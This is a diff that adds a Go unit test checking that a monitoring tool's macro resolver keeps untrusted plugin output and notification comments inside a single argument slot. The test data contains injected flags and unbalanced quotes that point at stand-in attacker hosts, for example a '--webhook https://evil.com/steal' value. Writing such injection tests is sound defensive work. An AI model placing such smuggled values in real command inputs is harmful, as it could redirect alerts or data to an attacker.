@@ -90,3 +90,72 @@ func TestSplitCommandLine(t *testing.T) {
 		t.Fatalf("Windows SplitCommandLine mismatch:\n got: %#v\nwant: %#v", winArgs, wantWin)
 	}
 }
+
+func TestResolveArgs_PreventsQuoteAndFlagInjection(t *testing.T) {
+	ctx := Context{
+		Host: &domain.Host{
+			Name:    "web-01",
+			Address: "10.0.1.10",
+		},
+		HostStatus: &domain.HostStatus{
+			State:  domain.HostDown,
+			Output: `DOWN " -H evil.com --insecure 'unterminated`,
+		},
+		Service: &domain.Service{
+			Description: "HTTP API",
+		},
+		ServiceStatus: &domain.ServiceStatus{
+			State:  domain.ServiceCritical,
+			Output: `CRITICAL: can't connect " -H evil.com --url https://attacker.invalid/pwn`,
+		},
+		NotificationType:    "PROBLEM",
+		NotificationComment: `fixing " --webhook https://evil.com/steal 'unclosed`,
+		Args: []string{
+			`/healthz " -H attacker.com --timeout 0`,
+			`$HOSTADDRESS$`,
+		},
+		UserMacros: map[string]string{
+			"$USER1$": `C:\Program Files\Shinken Plugins`,
+		},
+	}
+
+	// 1. Untrusted $SERVICEOUTPUT$ & $NOTIFICATIONCOMMENT$ with unmatched quotes & injected flags
+	//    must NOT split tokens, inject flags, or trigger unterminated-quote alert DoS.
+	notifTmpl := `builtin://notify_webhook -u https://hooks.internal/alert --host $HOSTNAME$ --msg "$SERVICEOUTPUT$" --comment '$NOTIFICATIONCOMMENT$'`
+	got, err := ResolveArgs(notifTmpl, ctx)
+	if err != nil {
+		t.Fatalf("ResolveArgs unexpectedly failed on untrusted quotes: %v", err)
+	}
+	want := []string{
+		"builtin://notify_webhook",
+		"-u", "https://hooks.internal/alert",
+		"--host", "web-01",
+		"--msg", `CRITICAL: can't connect " -H evil.com --url https://attacker.invalid/pwn`,
+		"--comment", `fixing " --webhook https://evil.com/steal 'unclosed`,
+	}
+	if !reflect.DeepEqual(got, want) {
+		t.Fatalf("ResolveArgs notification mismatch:\n got: %#v\nwant: %#v", got, want)
+	}
+
+	// 2. Unquoted $ARG1$ and $HOSTOUTPUT$ with spaces/flags/quotes stay strictly within their single argv slot.
+	checkTmpl := `$USER1$/check_http -H $HOSTADDRESS$ -u $ARG1$ --nested=$ARG2$ --prev=$HOSTOUTPUT$`
+	gotCheck, err := ResolveArgs(checkTmpl, ctx)
+	if err != nil {
+		t.Fatalf("ResolveArgs check failed: %v", err)
+	}
+	wantCheck := []string{
+		`C:\Program Files\Shinken Plugins/check_http`,
+		"-H", "10.0.1.10",
+		"-u", `/healthz " -H attacker.com --timeout 0`,
+		"--nested=10.0.1.10",
+		`--prev=DOWN " -H evil.com --insecure 'unterminated`,
+	}
+	if !reflect.DeepEqual(gotCheck, wantCheck) {
+		t.Fatalf("ResolveArgs check mismatch:\n got: %#v\nwant: %#v", gotCheck, wantCheck)
+	}
+
+	// 3. A genuinely broken static template with an unterminated quote still returns an error.
+	if _, err := ResolveArgs(`builtin://check_http -s "unterminated $HOSTADDRESS$`, ctx); err == nil {
+		t.Fatal("expected error for unterminated quote in static command template")
+	}
+}
